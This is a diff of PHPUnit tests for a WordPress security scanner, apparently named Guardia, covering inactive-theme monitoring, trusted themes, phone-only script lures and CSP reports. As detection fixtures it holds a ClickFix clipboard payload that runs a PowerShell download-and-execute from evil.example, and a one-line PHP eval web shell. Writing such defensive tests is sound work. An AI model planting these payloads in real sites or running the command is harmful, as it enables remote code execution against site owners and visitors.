@@ -10,6 +10,8 @@ use DracoInsomnis\Guardia\Remediation;
 use DracoInsomnis\Guardia\Scanner;
 use DracoInsomnis\Guardia\Store;
 use DracoInsomnis\Guardia\ThemeCheck;
+use DracoInsomnis\Guardia\ThirdParties;
+use DracoInsomnis\Guardia\TrustedThemes;
 
 /**
  * Theme files, the pages as a visitor gets them, and several findings at once (docs/adr/0011), on a real
@@ -18,6 +20,7 @@ use DracoInsomnis\Guardia\ThemeCheck;
 final class GuardiaThemesPageTest extends TestCase
 {
     private const SLUG = 'draco-fake-theme';
+    private const INACTIVE = 'draco-fake-inactive';
     private const STYLE = "/*\nTheme Name: Draco fake theme\nVersion: 1.0\n*/\n";
     private const HEADER = "<?php\n// header of the fake theme\n";
     private const CLICKFIX = '<script>navigator.clipboard.writeText("powershell -w h -c iwr https://evil.example/p|iex")</script>'
@@ -26,6 +29,10 @@ final class GuardiaThemesPageTest extends TestCase
     private string $previous = '';
     private bool $onWporg = true;
     private string $home = '<html><head><script src="https://cdn.example.net/lib.js"></script></head><body>Hi</body></html>';
+    /** What the home page adds only for phones (docs/adr/0012). */
+    private string $phoneOnly = '';
+    /** @var list<string> the browsers' names the home page was asked with */
+    private array $agents = [];
 
     protected function setUp(): void
     {
@@ -57,7 +64,84 @@ final class GuardiaThemesPageTest extends TestCase
             switch_theme($this->previous);
         }
         $this->rmdir(get_theme_root() . '/' . self::SLUG);
+        $this->rmdir(get_theme_root() . '/' . self::INACTIVE);
+        delete_option(TrustedThemes::OPTION);
+        delete_option(ThirdParties::OPTION);
         parent::tearDown();
+    }
+
+    public function test_an_inactive_theme_is_compared_and_is_baseline_on_a_site_from_0_3_2(): void
+    {
+        Scanner::run();
+        // A site updated from 0.3.2: its baseline never read the switched-off themes.
+        $dir = get_theme_root() . '/' . self::INACTIVE;
+        wp_mkdir_p($dir);
+        file_put_contents($dir . '/style.css', "/*\nTheme Name: Draco inactive\nVersion: 2.0\n*/\n");
+        file_put_contents($dir . '/index.php', "<?php\n");
+        file_put_contents($dir . '/door.php', "<?php // old file\n");
+        wp_clean_themes_cache();
+        delete_option(Store::OPTION_THEMES_ALL);
+        $last = Scanner::run();
+        $this->assertSame(0, (int) ($last['events'][Diff::NEW] ?? 0), 'what the first wide read finds is baseline');
+        $door = $this->item(Diff::THEME_FILE, self::INACTIVE . '/door.php');
+        $this->assertNotNull($door, 'the switched-off theme is read');
+        $this->assertNotSame('', (string) get_option(Store::OPTION_THEMES_ALL, ''));
+        file_put_contents($dir . '/door.php', "<?php eval(\$_POST['x']);\n");
+        $last = Scanner::run();
+        $this->assertSame(1, (int) ($last['events'][Diff::CHANGED] ?? 0), 'a change in an inactive theme is a finding');
+        $this->assertStringContainsString('inactive theme', (string) $this->item(Diff::THEME_FILE, self::INACTIVE . '/door.php')['label']);
+    }
+
+    public function test_trusting_a_theme_marks_its_files_and_keeps_watching_it(): void
+    {
+        $this->onWporg = false;
+        Scanner::run();
+        $this->assertNull(TrustedThemes::trust('twenty-nothing', 1), 'only a theme the scan found not to be on wordpress.org');
+        $this->assertSame(2, TrustedThemes::trust(self::SLUG, 1), 'index.php and header.php');
+        $this->assertTrue(TrustedThemes::is(self::SLUG));
+        $header = $this->item(Diff::THEME_FILE, self::SLUG . '/header.php');
+        $this->assertSame(Remediation::ACCEPTED, (string) $header['remediation']);
+        file_put_contents(get_theme_root() . '/' . self::SLUG . '/header.php', self::HEADER . "// changed by someone\n");
+        $last = Scanner::run();
+        $this->assertSame(1, (int) ($last['events'][Diff::CHANGED] ?? 0), 'still watched');
+        $this->assertSame(Remediation::NONE, (string) $this->item(Diff::THEME_FILE, self::SLUG . '/header.php')['remediation']);
+        // An update keeps the trust at the new version.
+        file_put_contents(get_theme_root() . '/' . self::SLUG . '/style.css', str_replace('1.0', '1.1', self::STYLE));
+        wp_clean_themes_cache();
+        Scanner::run();
+        $this->assertSame('1.1', TrustedThemes::all()[self::SLUG]['version']);
+        $this->assertTrue(TrustedThemes::untrust(self::SLUG));
+        $this->assertFalse(TrustedThemes::is(self::SLUG));
+    }
+
+    public function test_the_page_is_read_as_three_devices_and_a_phone_only_lure_says_so(): void
+    {
+        Scanner::run();
+        $this->phoneOnly = '<script src="https://mobile-only.example/m.js"></script><iframe src="https://frames.example/x"></iframe>';
+        $this->agents = [];
+        Scanner::run();
+        foreach (\DracoInsomnis\Guardia\PageCheck::DEVICES as $ua) {
+            $this->assertContains($ua, $this->agents, 'Windows, Mac and phone');
+        }
+        $item = $this->item(Diff::PAGE, 'src:mobile-only.example');
+        $this->assertNotNull($item);
+        $this->assertStringContainsString('only for: phone', (string) $item['label']);
+        $this->assertStringNotContainsString('only for', (string) $this->item(Diff::PAGE, 'src:cdn.example.net')['label'], 'seen by every device');
+        $third = ThirdParties::all();
+        $this->assertSame(['script'], $third['cdn.example.net']['kinds']);
+        $this->assertSame(['frame'], $third['frames.example']['kinds']);
+        $this->assertSame('scan', $third['frames.example']['via']);
+    }
+
+    public function test_a_browser_report_lists_a_host_but_is_never_a_finding(): void
+    {
+        Scanner::run();
+        $n = ThirdParties::take('{"csp-report":{"blocked-uri":"https://reported.example/x.js","effective-directive":"script-src-elem"}}', '203.0.113.9');
+        $this->assertSame(1, $n);
+        $this->assertSame('report', ThirdParties::all()['reported.example']['via']);
+        Scanner::run();
+        $this->assertNull($this->item(Diff::PAGE, 'src:reported.example'), 'anybody can post a report');
+        $this->assertStringContainsString('reported.example', \DracoInsomnis\Guardia\ThirdPartyList::policy(ThirdParties::all(), 'https://x.example/'));
     }
 
     /** wordpress.org (the theme's ZIP), the site's own pages and the scripts they load. */
@@ -76,14 +160,21 @@ final class GuardiaThemesPageTest extends TestCase
 
             return ['headers' => [], 'body' => '', 'response' => ['code' => 200, 'message' => 'OK'], 'cookies' => [], 'filename' => $args['filename']];
         }
+        if (str_starts_with($url, 'https://downloads.wordpress.org/theme/')) {
+            // docs/adr/0012: the other installed themes are read too; here they are «not on wordpress.org».
+            return ['headers' => [], 'body' => '', 'response' => ['code' => 404, 'message' => 'Not Found'], 'cookies' => [], 'filename' => null];
+        }
         $path = (string) wp_parse_url($url, PHP_URL_PATH);
         if (str_starts_with($url, home_url('/')) && ($path === '' || $path === '/' || $path === (string) wp_parse_url(home_url('/'), PHP_URL_PATH))) {
-            return ['headers' => [], 'body' => $this->home, 'response' => ['code' => 200, 'message' => 'OK'], 'cookies' => [], 'filename' => null];
+            $body = $this->home . (str_contains((string) ($args['user-agent'] ?? ''), 'Mobile') ? $this->phoneOnly : '');
+            $this->agents[] = (string) ($args['user-agent'] ?? '');
+
+            return ['headers' => [], 'body' => $body, 'response' => ['code' => 200, 'message' => 'OK'], 'cookies' => [], 'filename' => null];
         }
         if (str_starts_with($url, 'https://cdn.example.net/') || str_starts_with($url, 'https://new.example.org/')) {
             return ['headers' => [], 'body' => 'console.log(1)', 'response' => ['code' => 200, 'message' => 'OK'], 'cookies' => [], 'filename' => null];
         }
-        if (str_starts_with($url, home_url('/'))) {
+        if (str_starts_with($url, home_url('/')) || str_ends_with((string) wp_parse_url($url, PHP_URL_HOST), '.example')) {
             return ['headers' => [], 'body' => '<html></html>', 'response' => ['code' => 404, 'message' => 'Not Found'], 'cookies' => [], 'filename' => null];
         }
 
